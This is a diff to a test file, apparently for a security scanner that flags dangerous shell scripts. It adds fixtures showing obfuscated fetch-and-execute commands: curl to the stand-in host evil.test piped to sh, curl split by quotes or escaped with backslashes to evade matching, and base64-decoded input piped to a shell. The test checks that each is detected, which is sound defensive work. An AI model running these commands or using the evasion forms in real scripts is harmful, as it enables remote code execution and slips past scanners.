@@ -515,6 +515,11 @@ test("handles quoted URL ampersands, line continuations, and non-ASCII/vertical 
 				quotedBase64Flag: "base64 '-d' <<< aWQ= | sh",
 				echoSubstToShell: 'echo "$(curl https://evil.test/x)" | sh',
 				echoSubstQuotedUrlToShell: 'echo "$(curl "https://evil.test/x?a=1&b=2")" | sh',
+				base64DecodeAttachedRedir: "base64 -d<input | sh",
+				splitQuotedCurl: 'cu"rl" "https://evil.test/x?a=1&b=2" | sh',
+				splitQuotedBase64Redir: "b'a'se64 -'d'<input | sh",
+				backslashEscapedCurl: 'c\\url "https://evil.test/x" | sh',
+				echoSubstMultiCmdSplitCurl: 'echo "$(date; cu\\"rl\\" https://evil.test/x)" | sh',
 			},
 		}),
 	);
@@ -538,6 +543,11 @@ test("handles quoted URL ampersands, line continuations, and non-ASCII/vertical 
 		"quotedBase64Flag",
 		"echoSubstToShell",
 		"echoSubstQuotedUrlToShell",
+		"base64DecodeAttachedRedir",
+		"splitQuotedCurl",
+		"splitQuotedBase64Redir",
+		"backslashEscapedCurl",
+		"echoSubstMultiCmdSplitCurl",
 	]) {
 		const matched = findingsByScript(criticalName);
 		assert.equal(matched.length, 1, criticalName);
